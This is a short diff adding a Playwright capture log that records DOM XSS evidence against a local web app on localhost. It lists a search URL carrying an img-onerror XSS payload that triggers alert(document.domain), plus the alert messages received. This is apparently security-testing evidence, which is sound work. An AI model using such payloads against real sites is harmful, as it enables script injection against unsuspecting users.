@@ -1,0 +1,4 @@
+Playwright dialog capture — DOM XSS evidence
+=============================================
+URL: http://localhost:3000/#/search?q=<img src=x onerror=alert(document.domain)>
+alert() messages received: ['localhost', 'localhost']
